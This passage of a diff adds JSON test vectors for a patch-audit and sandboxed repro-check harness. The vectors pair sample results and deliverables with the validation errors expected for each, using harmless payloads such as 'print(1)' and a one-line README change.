+     "limitations": [
+      "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+      "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+      "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+     ]
+    }
+   ],
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "bad_result",
+    "field": null,
+    "job_sha256": null,
+    "verdict": null
+   }
+  },
+  {
+   "name": "bad job",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit"
+   },
+   "expect": {
+    "ok": false,
+    "code": "bad_job",
+    "field": "patch",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  },
+  {
+   "name": "job is an entry bundle",
+   "result": {
+    "protocol": "valun-harness-result/1",
+    "job_type": "patch-audit",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+    "verdict": "clean",
+    "patch_audit": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false,
+     "applies_cleanly": true,
+     "apply_problems": []
+    },
+    "limitations": [
+     "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+     "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+     "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "service": "repro-check",
+    "entry": "a.py",
+    "files": [
+     {
+      "path": "a.py",
+      "content": "print(1)\n"
+     }
+    ]
+   },
+   "expect": {
+    "ok": false,
+    "code": "bad_job",
+    "field": "job_type",
+    "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+    "verdict": "clean"
+   }
+  }
+ ],
+ "deliverables": [
+  {
+   "name": "genuine",
+   "deliverable": {
+    "protocol": "valun-deliverable/1",
+    "service": "repro-check",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "execution": {
+     "backend": "docker",
+     "exit_code": 0,
+     "timed_out": false,
+     "duration_ms": 812,
+     "stdout_sha256": "5916ee0811233f13e99a1d9b875c97f60486545a92eddc7d65f217de9dbaa572",
+     "stderr_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+     "stdout_preview": "VALUN-FINDING: {\"severity\":\"info\",\"summary\":\"ok\"}\n",
+     "stderr_preview": ""
+    },
+    "findings": [
+     {
+      "kind": "exit",
+      "severity": "info",
+      "summary": "the entry exited 0"
+     },
+     {
+      "kind": "program",
+      "severity": "info",
+      "summary": "ok"
+     }
+    ],
+    "model_review": null,
+    "limitations": [
+     "Ran in a container with no network, 1 CPU, 512 MB of memory, 64 processes, a read-only root and no capabilities, as an unprivileged user; the container image is trusted as published.",
+     "The deliverable records what the entry printed and how it exited; it does not show that the entry tests what its author says it tests."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "service": "repro-check",
+    "entry": "a.py",
+    "files": [
+     {
+      "path": "a.py",
+      "content": "print(1)\n"
+     }
+    ]
+   },
+   "expect": {
+    "ok": true,
+    "code": null,
+    "field": null,
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "backend": "docker"
+   }
+  },
+  {
+   "name": "genuine, alone",
+   "deliverable": {
+    "protocol": "valun-deliverable/1",
+    "service": "repro-check",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "execution": {
+     "backend": "docker",
+     "exit_code": 0,
+     "timed_out": false,
+     "duration_ms": 812,
+     "stdout_sha256": "5916ee0811233f13e99a1d9b875c97f60486545a92eddc7d65f217de9dbaa572",
+     "stderr_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+     "stdout_preview": "VALUN-FINDING: {\"severity\":\"info\",\"summary\":\"ok\"}\n",
+     "stderr_preview": ""
+    },
+    "findings": [
+     {
+      "kind": "exit",
+      "severity": "info",
+      "summary": "the entry exited 0"
+     },
+     {
+      "kind": "program",
+      "severity": "info",
+      "summary": "ok"
+     }
+    ],
+    "model_review": null,
+    "limitations": [
+     "Ran in a container with no network, 1 CPU, 512 MB of memory, 64 processes, a read-only root and no capabilities, as an unprivileged user; the container image is trusted as published.",
+     "The deliverable records what the entry printed and how it exited; it does not show that the entry tests what its author says it tests."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": true,
+    "code": null,
+    "field": null,
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "backend": "docker"
+   }
+  },
+  {
+   "name": "another bundle",
+   "deliverable": {
+    "protocol": "valun-deliverable/1",
+    "service": "repro-check",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "execution": {
+     "backend": "docker",
+     "exit_code": 0,
+     "timed_out": false,
+     "duration_ms": 812,
+     "stdout_sha256": "5916ee0811233f13e99a1d9b875c97f60486545a92eddc7d65f217de9dbaa572",
+     "stderr_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+     "stdout_preview": "VALUN-FINDING: {\"severity\":\"info\",\"summary\":\"ok\"}\n",
+     "stderr_preview": ""
+    },
+    "findings": [
+     {
+      "kind": "exit",
+      "severity": "info",
+      "summary": "the entry exited 0"
+     },
+     {
+      "kind": "program",
+      "severity": "info",
+      "summary": "ok"
+     }
+    ],
+    "model_review": null,
+    "limitations": [
+     "Ran in a container with no network, 1 CPU, 512 MB of memory, 64 processes, a read-only root and no capabilities, as an unprivileged user; the container image is trusted as published.",
+     "The deliverable records what the entry printed and how it exited; it does not show that the entry tests what its author says it tests."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "service": "repro-check",
+    "entry": "a.py",
+    "files": [
+     {
+      "path": "a.py",
+      "content": "print(2)\n"
+     }
+    ]
+   },
+   "expect": {
+    "ok": false,
+    "code": "bundle_mismatch",
+    "field": "bundle_sha256",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "backend": "docker"
+   }
+  },
+  {
+   "name": "another service",
+   "deliverable": {
+    "protocol": "valun-deliverable/1",
+    "service": "diff-fuzz",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "execution": {
+     "backend": "docker",
+     "exit_code": 0,
+     "timed_out": false,
+     "duration_ms": 812,
+     "stdout_sha256": "5916ee0811233f13e99a1d9b875c97f60486545a92eddc7d65f217de9dbaa572",
+     "stderr_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+     "stdout_preview": "VALUN-FINDING: {\"severity\":\"info\",\"summary\":\"ok\"}\n",
+     "stderr_preview": ""
+    },
+    "findings": [
+     {
+      "kind": "exit",
+      "severity": "info",
+      "summary": "the entry exited 0"
+     },
+     {
+      "kind": "program",
+      "severity": "info",
+      "summary": "ok"
+     }
+    ],
+    "model_review": null,
+    "limitations": [
+     "Ran in a container with no network, 1 CPU, 512 MB of memory, 64 processes, a read-only root and no capabilities, as an unprivileged user; the container image is trusted as published.",
+     "The deliverable records what the entry printed and how it exited; it does not show that the entry tests what its author says it tests."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "service": "repro-check",
+    "entry": "a.py",
+    "files": [
+     {
+      "path": "a.py",
+      "content": "print(1)\n"
+     }
+    ]
+   },
+   "expect": {
+    "ok": false,
+    "code": "bundle_mismatch",
+    "field": "service",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "backend": "docker"
+   }
+  },
+  {
+   "name": "timed out with an exit code",
+   "deliverable": {
+    "protocol": "valun-deliverable/1",
+    "service": "repro-check",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "execution": {
+     "backend": "docker",
+     "exit_code": 0,
+     "timed_out": true,
+     "duration_ms": 812,
+     "stdout_sha256": "5916ee0811233f13e99a1d9b875c97f60486545a92eddc7d65f217de9dbaa572",
+     "stderr_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+     "stdout_preview": "VALUN-FINDING: {\"severity\":\"info\",\"summary\":\"ok\"}\n",
+     "stderr_preview": ""
+    },
+    "findings": [
+     {
+      "kind": "exit",
+      "severity": "info",
+      "summary": "the entry exited 0"
+     },
+     {
+      "kind": "program",
+      "severity": "info",
+      "summary": "ok"
+     }
+    ],
+    "model_review": null,
+    "limitations": [
+     "Ran in a container with no network, 1 CPU, 512 MB of memory, 64 processes, a read-only root and no capabilities, as an unprivileged user; the container image is trusted as published.",
+     "The deliverable records what the entry printed and how it exited; it does not show that the entry tests what its author says it tests."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "bad_field",
+    "field": "execution.exit_code",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "backend": "docker"
+   }
+  },
+  {
+   "name": "exit code not an integer",
+   "deliverable": {
+    "protocol": "valun-deliverable/1",
+    "service": "repro-check",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "execution": {
+     "backend": "docker",
+     "exit_code": 0.5,
+     "timed_out": false,
+     "duration_ms": 812,
+     "stdout_sha256": "5916ee0811233f13e99a1d9b875c97f60486545a92eddc7d65f217de9dbaa572",
+     "stderr_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+     "stdout_preview": "VALUN-FINDING: {\"severity\":\"info\",\"summary\":\"ok\"}\n",
+     "stderr_preview": ""
+    },
+    "findings": [
+     {
+      "kind": "exit",
+      "severity": "info",
+      "summary": "the entry exited 0"
+     },
+     {
+      "kind": "program",
+      "severity": "info",
+      "summary": "ok"
+     }
+    ],
+    "model_review": null,
+    "limitations": [
+     "Ran in a container with no network, 1 CPU, 512 MB of memory, 64 processes, a read-only root and no capabilities, as an unprivileged user; the container image is trusted as published.",
+     "The deliverable records what the entry printed and how it exited; it does not show that the entry tests what its author says it tests."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "bad_field",
+    "field": "execution.exit_code",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "backend": "docker"
+   }
+  },
+  {
+   "name": "unknown backend",
+   "deliverable": {
+    "protocol": "valun-deliverable/1",
+    "service": "repro-check",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "execution": {
+     "backend": "vm",
+     "exit_code": 0,
+     "timed_out": false,
+     "duration_ms": 812,
+     "stdout_sha256": "5916ee0811233f13e99a1d9b875c97f60486545a92eddc7d65f217de9dbaa572",
+     "stderr_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+     "stdout_preview": "VALUN-FINDING: {\"severity\":\"info\",\"summary\":\"ok\"}\n",
+     "stderr_preview": ""
+    },
+    "findings": [
+     {
+      "kind": "exit",
+      "severity": "info",
+      "summary": "the entry exited 0"
+     },
+     {
+      "kind": "program",
+      "severity": "info",
+      "summary": "ok"
+     }
+    ],
+    "model_review": null,
+    "limitations": [
+     "Ran in a container with no network, 1 CPU, 512 MB of memory, 64 processes, a read-only root and no capabilities, as an unprivileged user; the container image is trusted as published.",
+     "The deliverable records what the entry printed and how it exited; it does not show that the entry tests what its author says it tests."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "bad_field",
+    "field": "execution.backend",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "backend": null
+   }
+  },
+  {
+   "name": "negative duration",
+   "deliverable": {
+    "protocol": "valun-deliverable/1",
+    "service": "repro-check",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "execution": {
+     "backend": "docker",
+     "exit_code": 0,
+     "timed_out": false,
+     "duration_ms": -1,
+     "stdout_sha256": "5916ee0811233f13e99a1d9b875c97f60486545a92eddc7d65f217de9dbaa572",
+     "stderr_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+     "stdout_preview": "VALUN-FINDING: {\"severity\":\"info\",\"summary\":\"ok\"}\n",
+     "stderr_preview": ""
+    },
+    "findings": [
+     {
+      "kind": "exit",
+      "severity": "info",
+      "summary": "the entry exited 0"
+     },
+     {
+      "kind": "program",
+      "severity": "info",
+      "summary": "ok"
+     }
+    ],
+    "model_review": null,
+    "limitations": [
+     "Ran in a container with no network, 1 CPU, 512 MB of memory, 64 processes, a read-only root and no capabilities, as an unprivileged user; the container image is trusted as published.",
+     "The deliverable records what the entry printed and how it exited; it does not show that the entry tests what its author says it tests."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "bad_field",
+    "field": "execution.duration_ms",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "backend": "docker"
+   }
+  },
+  {
+   "name": "unknown finding kind",
+   "deliverable": {
+    "protocol": "valun-deliverable/1",
+    "service": "repro-check",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "execution": {
+     "backend": "docker",
+     "exit_code": 0,
+     "timed_out": false,
+     "duration_ms": 812,
+     "stdout_sha256": "5916ee0811233f13e99a1d9b875c97f60486545a92eddc7d65f217de9dbaa572",
+     "stderr_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+     "stdout_preview": "VALUN-FINDING: {\"severity\":\"info\",\"summary\":\"ok\"}\n",
+     "stderr_preview": ""
+    },
+    "findings": [
+     {
+      "kind": "exit",
+      "severity": "info",
+      "summary": "the entry exited 0"
+     },
+     {
+      "kind": "program",
+      "severity": "info",
+      "summary": "ok"
+     },
+     {
+      "kind": "made-up",
+      "severity": "info",
+      "summary": "x"
+     }
+    ],
+    "model_review": null,
+    "limitations": [
+     "Ran in a container with no network, 1 CPU, 512 MB of memory, 64 processes, a read-only root and no capabilities, as an unprivileged user; the container image is trusted as published.",
+     "The deliverable records what the entry printed and how it exited; it does not show that the entry tests what its author says it tests."
+    ]
+   },
+   "job": null,
+   "expect": {
+    "ok": false,
+    "code": "bad_field",
+    "field": "findings[2]",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "backend": "docker"
+   }
+  },
+  {
+   "name": "a patch-audit job is not a bundle",
+   "deliverable": {
+    "protocol": "valun-deliverable/1",
+    "service": "repro-check",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "execution": {
+     "backend": "docker",
+     "exit_code": 0,
+     "timed_out": false,
+     "duration_ms": 812,
+     "stdout_sha256": "5916ee0811233f13e99a1d9b875c97f60486545a92eddc7d65f217de9dbaa572",
+     "stderr_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+     "stdout_preview": "VALUN-FINDING: {\"severity\":\"info\",\"summary\":\"ok\"}\n",
+     "stderr_preview": ""
+    },
+    "findings": [
+     {
+      "kind": "exit",
+      "severity": "info",
+      "summary": "the entry exited 0"
+     },
+     {
+      "kind": "program",
+      "severity": "info",
+      "summary": "ok"
+     }
+    ],
+    "model_review": null,
+    "limitations": [
+     "Ran in a container with no network, 1 CPU, 512 MB of memory, 64 processes, a read-only root and no capabilities, as an unprivileged user; the container image is trusted as published.",
+     "The deliverable records what the entry printed and how it exited; it does not show that the entry tests what its author says it tests."
+    ]
+   },
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n"
+   },
+   "expect": {
+    "ok": false,
+    "code": "bad_job",
+    "field": "service",
+    "bundle_sha256": "1bf4b3e2f27416d39878ed750e019ade983f83fb7039a51f3f59dcc24d60a8c8",
+    "backend": "docker"
+   }
+  }
+ ]
+}
